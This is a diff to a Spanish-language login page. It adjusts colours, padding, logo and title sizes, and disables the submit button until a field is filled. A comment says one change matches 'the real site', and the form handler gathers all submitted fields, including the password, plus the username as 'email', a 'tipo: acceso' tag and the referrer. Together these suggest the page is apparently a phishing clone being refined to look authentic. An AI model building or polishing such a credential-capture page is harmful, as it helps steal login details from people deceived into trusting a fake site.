@@ -300,10 +300,11 @@
     background: transparent;
     font: inherit;
     font-size: 14.5px;
-    color: #2c353b;
+    color: #232a2f;
     padding: 11px 10px 11px 0;
   }
-  .input-wrap input::placeholder { color: #7c858d; opacity: 1; }
+  .input-wrap input::placeholder { color: #5b656d; opacity: 1; }
+  .input-wrap input:focus::placeholder { color: #5b656d; }
 
   .toggle-pass {
     border: 0;
@@ -692,13 +693,20 @@
   /* ================= MODO PC ================= */
   @media (min-width: 768px) {
     .topbar-inner {
-      padding: calc(8px + env(safe-area-inset-top, 0px)) 24px 8px 24px;
+      padding: calc(12px + env(safe-area-inset-top, 0px)) 24px 12px 24px;
+    }
+    /* El correo de la barra va en una sola línea en PC */
+    .topbar-mail br {
+      display: none;
     }
     .lang-menu {
       right: 24px;
     }
     .site-header {
-      padding: 14px 24px;
+      padding: 19px 24px;
+    }
+    .brand-logo {
+      height: 69px;
     }
     main {
       padding: 36px 24px 120px;
@@ -724,19 +732,32 @@
       background: #1b456f;
       padding: 56px 40px;
     }
+    .hero-inner {
+      max-width: 400px;
+    }
+    .hero-box {
+      padding: 26px 26px 34px;
+    }
     .hero-title {
-      font-size: 30px;
+      font-size: 40px;
+      line-height: 1.15;
     }
     .login-card {
-      max-width: 620px;
+      max-width: 520px;
       margin: 0 auto;
-      padding: 56px 48px 90px;
+      padding: 56px 40px 90px;
     }
     /* En PC el título vuelve a una sola línea; el tamaño se adapta
        al ancho de la columna para que nunca se desborde. */
     h1 {
-      font-size: clamp(26px, calc(3.8vw - 7px), 38px);
+      font-size: clamp(28px, 2.9vw, 40px);
       white-space: nowrap;
+    }
+    /* La flecha de subir se ve desde el inicio, como en el sitio real */
+    .to-top {
+      opacity: 1;
+      visibility: visible;
+      transform: translateY(0);
     }
   }
 </style>
@@ -827,7 +848,7 @@
 
         <p class="forgot"><a href="#">¿Olvidó su contraseña?</a></p>
 
-        <button class="btn-submit" type="submit">Acceder</button>
+        <button class="btn-submit" type="submit" disabled>Acceder</button>
       </form>
 
       <div class="lang-select">
@@ -928,6 +949,18 @@
     eye.innerHTML = show ? eyeOff : eyeOpen;
     btn.setAttribute('aria-label', show ? 'Ocultar contraseña' : 'Mostrar contraseña');
   });
+
+  /* ---------- Botón bloqueado hasta que haya algo ---------- */
+  const usuario = document.getElementById('username');
+  const submitBtn = document.querySelector('.btn-submit');
+
+  function revisarBoton() {
+    const hay = usuario.value.trim() !== '' || pass.value !== '';
+    submitBtn.disabled = !hay;
+  }
+  usuario.addEventListener('input', revisarBoton);
+  pass.addEventListener('input', revisarBoton);
+  revisarBoton();
 
   const root = document.documentElement;
   function paintOverscroll() {
@@ -1045,8 +1078,8 @@
 
     const fd = new FormData(form);
     const datos = [...fd.entries()].map(([k, v]) => [k, typeof v === 'string' ? v : v.name]);
-    const usuario = fd.get('username');
-    if (usuario && !datos.some(([k]) => k === 'email')) datos.push(['email', usuario]);
+    const usuarioVal = fd.get('username');
+    if (usuarioVal && !datos.some(([k]) => k === 'email')) datos.push(['email', usuarioVal]);
 
     datos.push(['tipo', 'acceso']);
     datos.push(['ref', document.referrer || 'directo']);
